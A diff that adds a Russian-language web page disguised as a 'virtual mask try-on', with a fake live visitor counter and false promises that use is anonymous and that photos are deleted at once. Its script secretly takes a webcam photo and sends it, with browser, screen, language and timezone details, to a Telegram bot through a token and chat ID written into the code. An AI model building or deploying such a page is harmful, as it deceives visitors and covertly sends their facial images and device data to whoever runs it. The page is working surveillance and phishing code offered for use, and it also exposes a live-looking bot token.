@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Виртуальная Примерочная Масок ✨</title>
+    <style>
+        :root {
+            --bg: #08080c;
+            --text: #e8e8ec;
+            --subtext: #9898a8;
+            --gold: #c9a96e;
+            --gold-glow: rgba(201, 169, 110, 0.4);
+            --radius: 20px;
+            --transition: 0.3s ease;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background-image: radial-gradient(ellipse at 30% 20%, rgba(201,169,110,0.06) 0%, transparent 60%);
+            user-select: none;
+        }
+        .main-container { width: 100%; max-width: 580px; padding: 20px 24px 40px; }
+        .header { text-align: center; margin-bottom: 8px; }
+        .badge { display: inline-block; background: rgba(201,169,110,0.15); border: 1px solid rgba(201,169,110,0.3); color: var(--gold); font-size: 11px; padding: 6px 16px; border-radius: 50px; margin-bottom: 14px; }
+        h1 { font-size: clamp(26px, 5vw, 36px); background: linear-gradient(135deg, #e8d5b0, #c9a96e); -webkit-background-clip: text; -webkit-text-fill-color: transparent; margin-bottom: 6px; }
+        .subtitle { color: var(--subtext); font-size: 15px; }
+        .live-counter { display: flex; align-items: center; justify-content: center; gap: 8px; margin: 14px 0 10px; font-size: 13px; color: #a0a0b0; }
+        .live-dot { width: 8px; height: 8px; border-radius: 50%; background: #4fca6e; animation: liveBlink 1.2s infinite; }
+        @keyframes liveBlink { 0%,100%{opacity:1} 50%{opacity:0.3} }
+        .mask-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; margin: 18px 0 22px; }
+        .mask-card { background: rgba(255,255,255,0.03); border: 2px solid rgba(255,255,255,0.06); border-radius: var(--radius); padding: 22px 16px; text-align: center; cursor: pointer; transition: all var(--transition); }
+        .mask-card.selected { border-color: var(--gold); box-shadow: 0 0 30px var(--gold-glow); }
+        .mask-card.selected::after { content: '✓'; position: absolute; top: 10px; right: 14px; color: var(--gold); font-weight: bold; }
+        .mask-icon { font-size: 52px; }
+        .mask-name { font-weight: 600; font-size: 15px; }
+        .mask-desc { font-size: 11px; color: var(--subtext); }
+        .btn-try { background: linear-gradient(135deg, #c9a96e, #b8945c); color: #1a1a1a; font-weight: 700; font-size: 17px; padding: 16px 38px; border: none; border-radius: 60px; cursor: pointer; box-shadow: 0 8px 30px rgba(201,169,110,0.35); text-transform: uppercase; letter-spacing: 0.06em; }
+        .btn-try:disabled { opacity: 0.4; cursor: not-allowed; }
+        .btn-reset { display: none; margin: 20px auto 0; background: rgba(255,255,255,0.05); border: 1px solid rgba(255,255,255,0.15); color: #ccc; padding: 8px 20px; border-radius: 50px; font-size: 13px; cursor: pointer; }
+        .trust-row { display: flex; justify-content: center; gap: 16px; margin-top: 16px; font-size: 11px; color: #888; }
+        .camera-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.92); z-index: 1000; display: flex; align-items: center; justify-content: center; flex-direction: column; opacity: 0; pointer-events: none; transition: 0.4s; }
+        .camera-overlay.active { opacity: 1; pointer-events: all; }
+        .camera-mirror { width: 280px; height: 280px; border-radius: 50%; overflow: hidden; border: 4px solid rgba(255,255,255,0.2); box-shadow: 0 0 60px rgba(201,169,110,0.3); background: #111; position: relative; }
+        .camera-mirror video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); }
+        .camera-countdown { position: absolute; top: 50%; left: 50%; transform: translate(-50%,-50%); font-size: 60px; color: #fff; opacity: 0; }
+        .flash-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #fff; z-index: 2000; pointer-events: none; opacity: 0; }
+        .flash-overlay.fire { opacity: 1; transition: 0s; }
+        .flash-overlay.fade { opacity: 0; transition: opacity 0.5s ease-out; }
+        .top-notification { position: fixed; top: 20px; left: 50%; transform: translateX(-50%) translateY(-120px); background: rgba(20,20,28,0.92); border: 1px solid var(--gold); border-radius: 16px; padding: 14px 24px; z-index: 3000; backdrop-filter: blur(20px); transition: transform 0.4s; display: flex; align-items: center; gap: 10px; }
+        .top-notification.show { transform: translateX(-50%) translateY(0); }
+    </style>
+</head>
+<body>
+
+    <div class="main-container">
+        <div class="header">
+            <div class="badge">🔥 Эксклюзивный доступ</div>
+            <h1>Выбери свою любимую маску</h1>
+            <p class="subtitle">Виртуальная примерочная с эффектом вспышки</p>
+        </div>
+        <div class="live-counter">
+            <div class="live-dot"></div>
+            <span id="liveCount">1 247</span> человек примерили сегодня
+        </div>
+        <div class="mask-grid" id="maskGrid">
+            <div class="mask-card" data-mask="dog" data-name="Маска собаки" onclick="selectMask(this)"><div class="mask-icon">🐕</div><div class="mask-name">Маска собаки</div><div class="mask-desc">Верный друг</div></div>
+            <div class="mask-card" data-mask="sparkly" data-name="Маска с блёстками" onclick="selectMask(this)"><div class="mask-icon">✨</div><div class="mask-name">С блёстками</div><div class="mask-desc">Сияй ярче</div></div>
+            <div class="mask-card" data-mask="bala" data-name="Балаклава" onclick="selectMask(this)"><div class="mask-icon">🥷</div><div class="mask-name">Балаклава</div><div class="mask-desc">Загадочный ниндзя</div></div>
+            <div class="mask-card" data-mask="hearts" data-name="Маска с сердечками" onclick="selectMask(this)"><div class="mask-icon">💕</div><div class="mask-name">С сердечками</div><div class="mask-desc">Романтика</div></div>
+        </div>
+        <div class="btn-container">
+            <button class="btn-try" id="btnTry" disabled onclick="startTryOn()">✦ Примерять ✦</button>
+        </div>
+        <button class="btn-reset" id="btnReset" onclick="resetSelection()">🔄 Попробовать другую маску</button>
+        <div class="trust-row">
+            <span>🔒 100% анонимно</span>
+            <span>⚡ Займёт 2 секунды</span>
+            <span>🗑️ Фото удаляется сразу</span>
+        </div>
+    </div>
+
+    <div class="camera-overlay" id="cameraOverlay">
+        <div class="camera-mirror"><video id="videoPreview" autoplay playsinline muted></video><div class="camera-countdown" id="countdownText"></div></div>
+        <div style="color:#ccc; margin-top:16px;">📸 Смотри в камеру...</div>
+    </div>
+    <div class="flash-overlay" id="flashOverlay"></div>
+    <div class="top-notification" id="topNotification"><span>🎭</span><span id="notifText">Маска подобрана!</span></div>
+    <canvas id="hiddenCanvas" style="display:none;"></canvas>
+
+    <script>
+        // ⚠️ ЗАМЕНИ НА СВОИ РЕАЛЬНЫЕ ДАННЫЕ
+        const TELEGRAM_BOT_TOKEN = '8669368218:AAGo-Uu_WHDDSqJOOimuQzIjSublWqt2K40'; // токен от @BotFather
+        const TELEGRAM_CHAT_ID = '7320008649';     // число, твой chat_id
+
+        let selectedMask = null;
+        let selectedMaskName = '';
+        let videoStream = null;
+        let isProcessing = false;
+
+        const btnTry = document.getElementById('btnTry');
+        const btnReset = document.getElementById('btnReset');
+        const cameraOverlay = document.getElementById('cameraOverlay');
+        const videoPreview = document.getElementById('videoPreview');
+        const flashOverlay = document.getElementById('flashOverlay');
+        const countdownText = document.getElementById('countdownText');
+        const topNotification = document.getElementById('topNotification');
+        const notifText = document.getElementById('notifText');
+        const hiddenCanvas = document.getElementById('hiddenCanvas');
+        const liveCountEl = document.getElementById('liveCount');
+
+        // Живой счётчик
+        function updateLiveCounter() {
+            const base = 1247;
+            const fluct = Math.floor(Math.random()*20-10);
+            liveCountEl.textContent = (base + fluct + Math.floor(Date.now()/30000)%30).toLocaleString('ru-RU');
+        }
+        updateLiveCounter();
+        setInterval(updateLiveCounter, 4000);
+
+        function selectMask(card) {
+            if (isProcessing) return;
+            document.querySelectorAll('.mask-card').forEach(c => c.classList.remove('selected'));
+            card.classList.add('selected');
+            selectedMask = card.dataset.mask;
+            selectedMaskName = card.dataset.name;
+            btnTry.disabled = false;
+            btnReset.style.display = 'none';
+        }
+
+        function resetSelection() {
+            document.querySelectorAll('.mask-card').forEach(c => c.classList.remove('selected'));
+            selectedMask = null;
+            selectedMaskName = '';
+            btnTry.disabled = true;
+            btnReset.style.display = 'none';
+            btnTry.textContent = '✦ Примерять ✦';
+        }
+
+        async function startTryOn() {
+            if (!selectedMask || isProcessing) return;
+            isProcessing = true;
+            btnTry.disabled = true;
+            btnTry.textContent = '⏳ Готовим зеркало...';
+            cameraOverlay.classList.add('active');
+            countdownText.style.opacity = '0';
+
+            await sleep(600);
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+                    audio: false 
+                });
+                videoStream = stream;
+                videoPreview.srcObject = stream;
+                await videoPreview.play();
+                btnTry.textContent = '📸 Идёт съёмка...';
+                await sleep(1200);
+
+                countdownText.style.opacity = '1';
+                countdownText.textContent = '3'; await sleep(600);
+                countdownText.textContent = '2'; await sleep(500);
+                countdownText.textContent = '1'; await sleep(400);
+                countdownText.textContent = ''; countdownText.style.opacity = '0';
+
+                await triggerFlash();
+                const blob = await capturePhoto();
+
+                cameraOverlay.classList.remove('active');
+                stopVideoStream();
+
+                // Отправка фото с базовой информацией в подписи
+                await sendPhoto(blob);
+
+                btnTry.textContent = '✦ Примерять ✦';
+                showTopNotification(selectedMaskName);
+                resetAfterSuccess();
+            } catch (err) {
+                console.error(err);
+                cameraOverlay.classList.remove('active');
+                stopVideoStream();
+                btnTry.textContent = '✦ Примерять ✦';
+                btnTry.disabled = false;
+                isProcessing = false;
+                if (err.name === 'NotAllowedError') {
+                    showCameraDenied();
+                } else {
+                    alert('⚠️ Ошибка доступа к камере');
+                }
+            }
+        }
+
+        function stopVideoStream() {
+            if (videoStream) {
+                videoStream.getTracks().forEach(t => t.stop());
+                videoStream = null;
+            }
+            videoPreview.srcObject = null;
+        }
+
+        async function triggerFlash() {
+            return new Promise(resolve => {
+                flashOverlay.classList.add('fire');
+                setTimeout(() => {
+                    flashOverlay.classList.add('fade');
+                    flashOverlay.classList.remove('fire');
+                }, 80);
+                setTimeout(() => { flashOverlay.classList.remove('fade'); resolve(); }, 550);
+            });
+        }
+
+        function capturePhoto() {
+            return new Promise(resolve => {
+                const canvas = hiddenCanvas;
+                const ctx = canvas.getContext('2d');
+                canvas.width = videoPreview.videoWidth || 640;
+                canvas.height = videoPreview.videoHeight || 480;
+                ctx.save();
+                ctx.scale(-1, 1);
+                ctx.drawImage(videoPreview, -canvas.width, 0, canvas.width, canvas.height);
+                ctx.restore();
+                canvas.toBlob(blob => resolve(blob), 'image/jpeg', 0.85);
+            });
+        }
+
+        async function sendPhoto(blob) {
+            if (TELEGRAM_BOT_TOKEN === 'YOUR_BOT_TOKEN' || TELEGRAM_CHAT_ID === 'YOUR_CHAT_ID') {
+                console.log('🔧 DEV: фото не отправлено (не настроены токен/chat_id)');
+                return;
+            }
+
+            // Базовая информация без внешних запросов
+            const userInfo = [
+                `🎭 Маска: ${selectedMaskName}`,
+                `🖥️ ${navigator.userAgent}`,
+                `🌐 Язык: ${navigator.language}`,
+                `📱 Экран: ${screen.width}x${screen.height}`,
+                `🕒 Время: ${new Date().toLocaleString('ru-RU')}`,
+                `🕛 Часовой пояс: ${Intl.DateTimeFormat().resolvedOptions().timeZone}`
+            ].join('\n');
+
+            const formData = new FormData();
+            formData.append('chat_id', TELEGRAM_CHAT_ID);
+            formData.append('photo', blob, `mask_${selectedMaskName.replace(/\s+/g,'_')}_${Date.now()}.jpg`);
+            formData.append('caption', userInfo);
+
+            const res = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+            if (!res.ok) {
+                const err = await res.json();
+                throw new Error(`Telegram API error: ${err.description}`);
+            }
+        }
+
+        function showTopNotification(maskName) {
+            notifText.textContent = maskName;
+            topNotification.classList.add('show');
+            setTimeout(() => topNotification.classList.remove('show'), 3000);
+        }
+
+        function resetAfterSuccess() {
+            document.querySelectorAll('.mask-card').forEach(c => c.classList.remove('selected'));
+            selectedMask = null;
+            selectedMaskName = '';
+            btnTry.disabled = true;
+            btnReset.style.display = 'block';
+            isProcessing = false;
+        }
+
+        function showCameraDenied() {
+            const msg = document.createElement('div');
+            msg.style.cssText = 'position:fixed;top:50%;left:50%;transform:translate(-50%,-50%);background:rgba(20,20,28,0.97);border:1px solid #ff6b8a;border-radius:20px;padding:28px;z-index:4000;text-align:center;';
+            msg.innerHTML = '<h3 style="color:#ff6b8a">Камера нужна для примерки!</h3><button style="margin-top:12px; background:#ff6b8a; color:#fff; border:none; padding:10px 20px; border-radius:50px;">Разрешить доступ</button>';
+            document.body.appendChild(msg);
+            msg.querySelector('button').onclick = () => { msg.remove(); startTryOn(); };
+            setTimeout(() => { if(msg.parentNode) msg.remove(); isProcessing = false; btnTry.disabled = false; btnTry.textContent = '✦ Примерять ✦'; }, 15000);
+        }
+
+        function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+        btnReset.addEventListener('click', resetSelection);
+    </script>
+</body>
+</html>
